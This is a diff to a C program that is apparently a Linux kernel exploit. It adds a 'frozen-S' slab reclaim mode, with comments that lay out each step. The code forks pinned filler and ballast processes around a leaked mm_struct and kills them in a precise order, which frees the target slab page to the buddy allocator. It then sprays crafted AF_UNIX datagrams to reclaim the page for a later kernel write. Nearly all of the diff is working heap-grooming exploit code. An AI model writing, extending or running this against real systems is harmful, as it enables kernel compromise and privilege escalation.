@@ -70,6 +70,7 @@ static int g_verify_s = 0;      /* safe owner=0 probe: verify page S is ours bef
 static int g_keep_partial = 0;  /* ballast sleepers: keep >=14 partial mm slabs on node list */
 static int g_batch_posts = 0;   /* --keep-partial wave2 variant: batch kill ballast+posts */
 static int g_mem_dbg = 0;       /* print /proc/meminfo MemFree/Slab at reclaim milestones */
+static int g_frozen_s = 0;      /* --frozen-s: 36-fill frozen-S + 14-seed drain discard */
 static pid_t *g_bpids = NULL;
 static int g_bn = 0;
 static int g_hold = 0;
@@ -403,15 +404,24 @@ static uint64_t now_ms(void) {
     return (uint64_t)t.tv_sec * 1000ull + (uint64_t)t.tv_nsec / 1000000ull;
 }
 
-static pid_t fork_sleeper(void) {
+static pid_t fork_sleeper_cpu(int cpu) {
     pid_t p = fork();
     if (p == 0) {
         prctl(PR_SET_PDEATHSIG, SIGKILL, 0, 0, 0);
         if (getppid() == 1) _exit(0);
-        pin_cpu(g_parent_cpu); /* exit/free mm on the controlled CPU */
+        pin_cpu(cpu); /* exit/free mm on this CPU */
         for (;;) pause();
     }
     return p;
+}
+static pid_t fork_sleeper(void) { return fork_sleeper_cpu(g_parent_cpu); }
+
+/* poll-reap while staying runnable on the parent CPU (blocking waitpid lets
+ * other tasks run on that CPU and can steal the frozen slab from its
+ * per-CPU partial list). */
+static void waitpid_spin(pid_t p) {
+    if (p <= 0) return;
+    while (waitpid(p, NULL, WNOHANG) == 0) sched_yield();
 }
 
 /* Sequential kill+reap in fork order: children in the same mm slab are
@@ -1416,6 +1426,239 @@ static void memdbg(const char *tag) {
     fflush(stdout);
 }
 
+
+/* ---- frozen-S reclaim (SLUB cpu_partial -> unfreeze_partials discard) ----
+ *  1. Fork 36 fillers before + 36 after the leak child: any slab the leak
+ *     lands in is 100% ours (36 consecutive allocations cover a slab
+ *     regardless of SLAB_FREELIST_RANDOM slot order / slab offset).
+ *  2. Leak succeeds -> fork ballast (576) on parent CPU while the leak child
+ *     is parked at the gate and S is still full (ballast cannot enter S).
+ *  3. Release the gate: the leak child is single-threaded (ks_worker joins
+ *     its thread pile), so exit_mm() frees its mm on the parent CPU ->
+ *     S full->35 => frozen on the parent CPU's cpu_partial (pobjects=1).
+ *  4. Kill the 72 pre/post fillers: they are pinned to OTHER CPUs, so S's
+ *     remaining 35 objects are freed cross-CPU into the frozen slab
+ *     (was_frozen path, no list ops) -> S empty & still frozen on parent
+ *     CPU.  Other slabs freeze on the other CPUs' cpu_partial lists.
+ *  5. Kill 14 seed ballast children (one per distinct full slab, spaced
+ *     MM_OBJS apart), pinned to the parent CPU: each first-free freezes its
+ *     slab (pobjects +1).  On the 14th, pobjects crosses >13 ->
+ *     unfreeze_partials() walks the list newest-first, adds the 13 partial
+ *     seeds to node partial (nr_partial>=5), and finally discards empty S
+ *     to buddy (inuse==0 && nr_partial >= min_partial).
+ *  6. Immediately burst dgrams on the same CPU to claim S as kmalloc-4096.
+ * ------------------------------------------------------------------------- */
+#define FS_FILL_N   36
+#define FS_BALLAST  576
+#define FS_SEEDS    14
+
+static int run_frozen_s(struct ks_out *o, uint64_t *out_S) {
+    int avail[16], na = get_online_cpus(avail, 16);
+    int oth[8], no = 0;
+    for (int i = 0; i < na; i++)
+        if (avail[i] != g_parent_cpu && no < 8) oth[no++] = avail[i];
+    if (!no) oth[no++] = g_parent_cpu;
+    printf("[rc] fs: parent_cpu=%d fill=%d ballast=%d seeds=%d other_cpus=",
+           g_parent_cpu, FS_FILL_N, FS_BALLAST, FS_SEEDS);
+    for (int i = 0; i < no; i++) printf("%s%d", i ? "," : "", oth[i]);
+    printf(" t=%llums\n", (unsigned long long)(now_ms() - g_t0));
+    fflush(stdout);
+
+    volatile int *kgate = mmap(NULL, 4096, PROT_READ | PROT_WRITE,
+                              MAP_SHARED | MAP_ANONYMOUS, -1, 0);
+    if (kgate == MAP_FAILED) kgate = NULL;
+    pid_t pre[FS_FILL_N], post[FS_FILL_N], leak = -1;
+    int npre = 0, npost = 0;
+    uint64_t mm = 0;
+    for (int attempt = 0; attempt < 4; attempt++) {
+        memset(o, 0, 4096);
+        if (kgate) kgate[0] = kgate[1] = 0;
+        npre = npost = 0; leak = -1;
+        for (int i = 0; i < FS_FILL_N; i++) {
+            pid_t p = fork_sleeper_cpu(oth[i % no]);
+            if (p <= 0) { printf("[rc] fs fork pre fail i=%d errno=%d\n", i, errno); break; }
+            pre[npre++] = p;
+        }
+        leak = fork();
+        if (leak == 0) {
+            ks_worker(o);
+            pin_cpu(g_parent_cpu);
+            if (kgate) {
+                kgate[0] = 1;
+                while (!kgate[1]) usleep(1000);
+            }
+            _exit(0);
+        }
+        if (leak <= 0) { printf("[rc] fs fork leak fail errno=%d\n", errno); leak = -1; break; }
+        for (int i = 0; i < FS_FILL_N; i++) {
+            pid_t p = fork_sleeper_cpu(oth[i % no]);
+            if (p <= 0) { printf("[rc] fs fork post fail i=%d errno=%d\n", i, errno); break; }
+            post[npost++] = p;
+        }
+        printf("[rc] fs attempt=%d pre=%d post=%d t=%llums\n", attempt, npre, npost,
+               (unsigned long long)(now_ms() - g_t0));
+        fflush(stdout);
+        int lw = 0;
+        while (!o->done && lw++ < 180000) usleep(1000);
+        int gw = 0;
+        while (kgate && !kgate[0] && gw++ < 20000) usleep(1000);
+        if (o->done && o->mm && o->model_ok == 1 && kgate && kgate[0]) {
+            mm = o->mm;
+            break;
+        }
+        printf("[rc] fs attempt %d rejected (done=%d model_ok=%d ncons=%d gate=%d) -> retry\n",
+               attempt, o->done, o->model_ok, o->ncons, kgate ? kgate[0] : -1);
+        fflush(stdout);
+        if (kgate) kgate[1] = 1;
+        if (leak > 0) { waitpid_spin(leak); leak = -1; }
+        kill_reap_all(pre, npre);
+        kill_reap_all(post, npost);
+        npre = npost = 0;
+    }
+    if (!mm || leak <= 0 || !kgate) {
+        printf("[rc] fs leak failed -> abort\n");
+        if (kgate) kgate[1] = 1;
+        if (leak > 0) waitpid_spin(leak);
+        kill_reap_all(pre, npre);
+        kill_reap_all(post, npost);
+        return 1;
+    }
+    uint64_t S = mm & ~(SLAB_BYTES - 1);
+    uint64_t mm_off = mm & (SLAB_BYTES - 1);
+    printf("[rc] leak done mm=%#llx page_base=%#llx ncons=%d model_ok=%d t=%llums\n",
+           (unsigned long long)mm, (unsigned long long)S, o->ncons, o->model_ok,
+           (unsigned long long)(now_ms() - g_t0));
+    printf("[rc] S=%#llx mm_off=%#llx (obj #%llu of %d, stride %#llx)\n",
+           (unsigned long long)S, (unsigned long long)mm_off,
+           (unsigned long long)(mm_off / MM_STRIDE), (int)MM_OBJS,
+           (unsigned long long)MM_STRIDE);
+    fflush(stdout);
+
+    pid_t *bp = calloc(FS_BALLAST, sizeof(pid_t));
+    int bn = 0;
+    if (bp) {
+        for (int i = 0; i < FS_BALLAST; i++) {
+            pid_t p = fork_sleeper();
+            if (p <= 0) break;
+            bp[bn++] = p;
+        }
+    }
+    int need_b = 72 + (int)MM_OBJS * (FS_SEEDS - 1) + 1;
+    printf("[rc] fs ballast=%d (need>=%d) t=%llums\n", bn, need_b,
+           (unsigned long long)(now_ms() - g_t0));
+    fflush(stdout);
+    if (bn < need_b) {
+        printf("[rc] fs ballast too few -> abort\n");
+        if (kgate) kgate[1] = 1;
+        waitpid_spin(leak);
+        kill_reap_all(pre, npre);
+        kill_reap_all(post, npost);
+        kill_reap_all(bp, bn);
+        return 1;
+    }
+
+    /* sockets + payload + prefill BEFORE S is freed */
+    for (int i = 0; i < g_burst_socks; i++) {
+        if (socketpair(AF_UNIX, SOCK_DGRAM | SOCK_CLOEXEC, 0, g_bv[i]) < 0) {
+            printf("[rc] burst socketpair %d failed errno=%d\n", i, errno);
+            g_burst_socks = i; break;
+        }
+        int bufsz = 8 << 20;
+        setsockopt(g_bv[i][0], SOL_SOCKET, SO_SNDBUF, &bufsz, sizeof bufsz);
+        setsockopt(g_bv[i][1], SOL_SOCKET, SO_RCVBUF, &bufsz, sizeof bufsz);
+    }
+    for (int i = 0; i < g_spray_socks; i++) {
+        if (socketpair(AF_UNIX, SOCK_DGRAM | SOCK_CLOEXEC, 0, g_sv[i]) < 0) {
+            printf("[rc] spray socketpair %d failed errno=%d\n", i, errno);
+            g_spray_socks = i; break;
+        }
+        int bufsz = 8 << 20;
+        setsockopt(g_sv[i][0], SOL_SOCKET, SO_SNDBUF, &bufsz, sizeof bufsz);
+        setsockopt(g_sv[i][1], SOL_SOCKET, SO_RCVBUF, &bufsz, sizeof bufsz);
+    }
+    uint8_t *payload = malloc(SPRAY_LEN);
+    if (!payload) return 1;
+    build_payload(payload, S);
+    printf("[rc] sockets ready burst=%d spray=%d t=%llums\n",
+           g_burst_socks, g_spray_socks, (unsigned long long)(now_ms() - g_t0));
+    fflush(stdout);
+    int pre1 = 0, pre2 = 0;
+    int want = g_prefill + g_topup;
+    if (g_do_spray && want > 0) {
+        for (int i = 0; i < g_spray_socks && (pre1 + pre2) < want; i++) {
+            for (int k = 0; k < 4096 && (pre1 + pre2) < want; k++) {
+                *(uint32_t *)(payload + RC_IDX_OFF) = (uint32_t)(pre1 + pre2);
+                if (send(g_sv[i][0], payload, SPRAY_LEN, MSG_DONTWAIT) != (ssize_t)SPRAY_LEN)
+                    break;
+                if (pre1 < g_prefill) pre1++; else pre2++;
+            }
+        }
+        printf("[rc] prefill sent=%d+%d t=%llums\n", pre1, pre2,
+               (unsigned long long)(now_ms() - g_t0));
+        fflush(stdout);
+    }
+
+    uint64_t tcrit = now_ms();
+    kgate[1] = 1;
+    waitpid_spin(leak);
+    leak = -1;
+    printf("[rc] fs leak reaped (S frozen on cpu%d) t=%llums\n", g_parent_cpu,
+           (unsigned long long)(now_ms() - g_t0));
+    fflush(stdout);
+
+    for (int i = 0; i < npre; i++) kill(pre[i], SIGKILL);
+    for (int i = 0; i < npost; i++) kill(post[i], SIGKILL);
+    for (int i = 0; i < npre; i++) waitpid_spin(pre[i]);
+    for (int i = 0; i < npost; i++) waitpid_spin(post[i]);
+    printf("[rc] fs window freed=%d t=%llums (%llums since leak)\n", npre + npost,
+           (unsigned long long)(now_ms() - g_t0),
+           (unsigned long long)(now_ms() - tcrit));
+    fflush(stdout);
+
+    int sd = 0;
+    for (int k = 0; k < FS_SEEDS; k++) {
+        int idx = 72 + (int)MM_OBJS * k;
+        if (idx >= bn) break;
+        pid_t p = bp[idx];
+        if (p <= 0) continue;
+        kill(p, SIGKILL);
+        waitpid_spin(p);
+        bp[idx] = -1;
+        sd++;
+    }
+    printf("[rc] fs seeds=%d (drain+discard S) t=%llums (%llums since leak)\n", sd,
+           (unsigned long long)(now_ms() - g_t0),
+           (unsigned long long)(now_ms() - tcrit));
+    fflush(stdout);
+
+    uint64_t ts = now_ms();
+    g_burst_sent = 0;
+    int base_idx = pre1 + pre2;
+    if (g_max_dgrams < 1) g_max_dgrams = 1;
+    for (int i = 0; i < g_burst_socks && g_burst_sent < g_max_dgrams; i++) {
+        *(uint32_t *)(payload + RC_IDX_OFF) = (uint32_t)(base_idx + g_burst_sent);
+        if (send(g_bv[i][0], payload, SPRAY_LEN, MSG_DONTWAIT) == (ssize_t)SPRAY_LEN)
+            g_burst_sent++;
+    }
+    printf("[rc] burst sent=%d (prefill %d+%d) total=%d t=%llums in %llums\n",
+           g_burst_sent, pre1, pre2, base_idx + g_burst_sent,
+           (unsigned long long)(now_ms() - g_t0),
+           (unsigned long long)(now_ms() - ts));
+    fflush(stdout);
+    memdbg("burst");
+    *out_S = S;
+
+    uint64_t tc = now_ms();
+    kill_reap_all(bp, bn);
+    free(bp);
+    printf("[rc] fs ballast cleanup done t=%llums (%llums)\n",
+           (unsigned long long)(now_ms() - g_t0),
+           (unsigned long long)(now_ms() - tc));
+    fflush(stdout);
+    free(payload);
+    return 0;
+}
+
 int main(int argc, char **argv) {
     for (int i = 1; i < argc; i++) {
         if (!strcmp(argv[i], "--pre-slabs") && i + 1 < argc) g_pre_slabs = atoi(argv[++i]);
@@ -1456,6 +1699,7 @@ int main(int argc, char **argv) {
         else if (!strcmp(argv[i], "--keep-partial")) g_keep_partial = 1;
         else if (!strcmp(argv[i], "--batch-posts")) { g_keep_partial = 1; g_batch_posts = 1; }
         else if (!strcmp(argv[i], "--mem-dbg")) g_mem_dbg = 1;
+        else if (!strcmp(argv[i], "--frozen-s")) g_frozen_s = 1;
         else if (!strcmp(argv[i], "--hold")) g_hold = 1;
         else if (!strcmp(argv[i], "--kaslr-probe")) g_kaslr_probe = 1;
         else if (!strcmp(argv[i], "--kp-reps") && i + 1 < argc) g_kp_reps = atoi(argv[++i]);
@@ -1537,6 +1781,14 @@ int main(int argc, char **argv) {
         }
     }
 
+    uint64_t S = 0;
+    if (g_frozen_s) {
+        int frc = run_frozen_s(o, &S);
+        if (frc) { printf("[rc] frozen-s reclaim failed rc=%d\n", frc); return frc; }
+        if (g_do_peek) peek_scan(S);
+        goto after_burst;
+    }
+
     /* ---- 1. pre sleepers (fill whole order-3 mm slabs) ---------------- */
     pid_t pids[RC_MAX_PIDS];
     int npids = 0;
@@ -1587,7 +1839,7 @@ int main(int argc, char **argv) {
         /* Wait until the leak child is parked at the gate (mm still allocated,
          * S slab still full), then fork ballast thoroughly clear of S. */
         for (int gw = 0; kgate && gw < 3000 && !kgate[0]; gw++) usleep(1000);
-        if (g_keep_partial && !g_bpids) {
+        if (g_keep_partial && !g_bpids && o->done && o->mm && o->model_ok == 1) {
             int bn_max = (int)MM_OBJS * 16;
             g_bpids = calloc((size_t)bn_max, sizeof(pid_t));
             if (g_bpids) {
@@ -1617,7 +1869,7 @@ int main(int argc, char **argv) {
         kill_reap_all(pids, npids);
         return 1;
     }
-    uint64_t S = mm & ~(SLAB_BYTES - 1);
+    S = mm & ~(SLAB_BYTES - 1);
     uint64_t mm_off = mm & (SLAB_BYTES - 1);
     printf("[rc] S=%#llx mm_off=%#llx (obj #%llu of %d, stride %#llx)\n",
            (unsigned long long)S, (unsigned long long)mm_off,
@@ -1815,6 +2067,7 @@ after_wave2:
         memdbg("burst");
         if (g_do_peek) peek_scan(S);
     }
+after_burst:
 
     /* ---- 7a2. stage 3 marker: stamp/trigger walk -> kernel write into S --- */
     if (g_oracle) {
